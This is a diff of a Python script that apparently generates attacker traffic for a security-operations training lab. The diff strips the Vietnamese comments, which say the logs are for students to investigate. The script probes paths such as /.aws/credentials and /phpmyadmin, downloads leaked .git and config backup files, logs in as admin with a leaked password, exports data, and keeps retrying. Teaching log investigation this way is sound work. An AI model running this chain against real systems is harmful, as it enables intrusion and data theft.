@@ -1,6 +1,4 @@
 #!/usr/bin/env python3
-# soc-secrets-leak - attacker (an): quet lo .git/backup, chiem credential, dang nhap, xuat du lieu.
-# Chay lien tuc tu 172.20.0.5 de SIEM/log ghi nhan cho sinh vien dieu tra.
 import urllib.request, urllib.parse, http.cookiejar, random, time, sys
 
 B = "http://target"
@@ -41,7 +39,6 @@ def post(op, path, data):
     except Exception as e:
         return None, str(e)
 
-# ===== 0) Cho app san sang =====
 op = session()
 for _ in range(120):
     c, _b = get(op, "/")
@@ -50,7 +47,6 @@ for _ in range(120):
     time.sleep(2)
 log("MARKER attacker: app da san sang, bat dau chuoi tan cong")
 
-# ===== 1) Nhieu: quet nhieu duong dan ngau nhien, hau het 404 =====
 NOISE_PATHS = [
     "/admin-old", "/backup", "/uploads/shell.php", "/wp-login.php", "/phpmyadmin",
     "/.aws/credentials", "/server-status", "/.htaccess", "/vendor/", "/composer.json",
@@ -66,13 +62,10 @@ def noise_burst(n):
 log("MARKER attacker: bat dau quet nhieu (noise)")
 noise_burst(65)
 
-# ===== 2) Crawler thu hai: chi tham do .git/HEAD, KHONG tai gi them =====
-# (de SV phan biet: mot IP chi do, mot IP thuc su lay du lieu)
 for _ in range(3):
     get(op, "/.git/HEAD")
     time.sleep(random.uniform(1, 3))
 
-# ===== 3) Moc LEAK: tai that cac artifact bi lo, retry den khi thanh cong =====
 LEAK_PATHS = ["/.git/HEAD", "/.git/config", "/.git/logs/HEAD", "/config.php.bak-BAKNUM"]
 
 def confirm_leak():
@@ -92,15 +85,11 @@ for attempt in range(30):
 else:
     log("MARKER attacker: CANH BAO khong tai duoc artifact lo sau nhieu lan thu")
 
-# Luu y: file .env.old (SMTP_PASS) KHONG bao gio bi dung toi - de danh cho scoping.
 
-# ===== 4) Nghi 120 giay roi dang nhap bang credential lo (TIME_LOGIN) =====
 time.sleep(120)
 
 def try_login():
     c, _b = post(op, "/login.php", {"username": "admin", "password": "Adm-ADMNUM"})
-    # urllib tu dong theo redirect 302 -> trang dashboard tra ve 200 khi dang nhap dung;
-    # login.php tra 401 (khong redirect) khi sai, nen 200 la dau hieu dung cua thanh cong.
     return c == 200
 
 for attempt in range(30):
@@ -111,7 +100,6 @@ for attempt in range(30):
 else:
     log("MARKER attacker: CANH BAO dang nhap that bai sau nhieu lan thu")
 
-# ===== 5) Nghi 120 giay roi xuat du lieu (TIME_EXPORT) =====
 time.sleep(120)
 
 def try_export():
@@ -126,12 +114,10 @@ for attempt in range(30):
 else:
     log("MARKER attacker: CANH BAO xuat du lieu that bai sau nhieu lan thu")
 
-# ===== 6) Vong lap vinh vien: dang nhap lai dinh ky + probe nhay cam/lanh tinh =====
-# Sau khi SV xoay khoa, cac lan dang nhap lai nay phai that bai (LOGIN_FAIL trong auth.log).
 log("MARKER attacker: chuyen sang vong lap dinh ky (kiem tra ton tai)")
 while True:
     try_login()
-    get(op, "/config.php.bak-BAKNUM")       # probe nhay cam
-    get(op, "/favicon.ico")                  # probe lanh tinh (marker: luon 200 hoac 404 on dinh)
+    get(op, "/config.php.bak-BAKNUM")
+    get(op, "/favicon.ico")
     noise_burst(5)
     time.sleep(random.uniform(60, 90))
